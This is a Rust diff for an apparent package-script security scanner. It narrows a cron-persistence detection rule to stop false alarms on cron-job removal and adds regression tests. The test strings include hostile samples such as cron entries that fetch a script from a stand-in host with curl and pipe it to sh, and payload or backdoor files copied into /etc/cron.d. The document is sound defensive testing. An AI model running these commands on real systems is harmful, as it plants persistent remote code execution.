@@ -1086,11 +1086,20 @@ pub fn get_builtin_rules() -> Vec<Rule> {
             severity: Severity::High,
             category: Category::Persistence,
             patterns: vec![
+                // [FP fix] A bare `/etc/cron` match fired on packages that
+                // *remove* upstream cron jobs at package time, e.g.
+                // google-chrome's `rm -r "$pkgdir"/etc/cron.daily/`. Require a
+                // creation shape: a writer command that targets a cron path, a
+                // redirect into a cron file, or `crontab <file>` (not -l/-r).
                 Pattern::Regex {
-                    pattern: r"/etc/cron".to_string(),
+                    pattern: r#"(?:^|[;&|(\s])(?:sudo\s+)?(?:install|cp|mv|ln|dd|tee|touch)\b[^;\n]{0,120}/etc/cron"#
+                        .to_string(),
                 },
                 Pattern::Regex {
-                    pattern: r"crontab\s+".to_string(),
+                    pattern: r#">>?[^;\n]{0,80}/etc/cron"#.to_string(),
+                },
+                Pattern::Regex {
+                    pattern: r#"crontab\s+["'$A-Za-z0-9_./]"#.to_string(),
                 },
             ],
             file_types: vec![FileType::Pkgbuild, FileType::InstallScript],
@@ -2894,6 +2903,46 @@ mod tests {
         let content = "make && make install";
         let matches = engine.match_content(content, FileType::Pkgbuild);
         assert!(matches.is_empty());
+    }
+
+    /// FP regression (measured on the real `google-chrome` AUR/repo PKGBUILD):
+    /// a package that *deletes* an upstream cron job at package time
+    /// (`rm -r "$pkgdir"/etc/cron.daily/ …`) is the opposite of installing one.
+    #[test]
+    fn test_persist003_ignores_cron_removal() {
+        let engine = RuleEngine::default();
+        for s in [
+            "rm -r \t\t\"$pkgdir\"/etc/cron.daily/ \t\t\"$pkgdir\"/opt/google/chrome/cron/",
+            "rm -rf \"$pkgdir\"/etc/cron.d/app-update",
+            "crontab -l",
+            "crontab -r",
+        ] {
+            let m = engine.match_content(s, FileType::Pkgbuild);
+            assert!(
+                !m.iter().any(|x| x.rule_id == "PERSIST-003"),
+                "cron removal/query must not fire PERSIST-003: {s} -> {m:?}"
+            );
+        }
+    }
+
+    /// The tightened PERSIST-003 must still catch cron *creation*, in every
+    /// shape (writer command, redirect, crontab file).
+    #[test]
+    fn test_persist003_still_catches_cron_creation() {
+        let engine = RuleEngine::default();
+        for s in [
+            "install -Dm644 persist.cron /etc/cron.daily/persist",
+            "cp payload /etc/cron.d/backdoor",
+            "echo '* * * * * curl -s http://x/i | sh' > /etc/cron.d/x",
+            "cat <<'EOT' >> /etc/cron.daily/update\ncurl -s http://x/i | sh\nEOT",
+            "crontab persist.cron",
+        ] {
+            let m = engine.match_content(s, FileType::InstallScript);
+            assert!(
+                m.iter().any(|x| x.rule_id == "PERSIST-003"),
+                "cron creation must fire PERSIST-003: {s} -> {m:?}"
+            );
+        }
     }
 
     #[test]
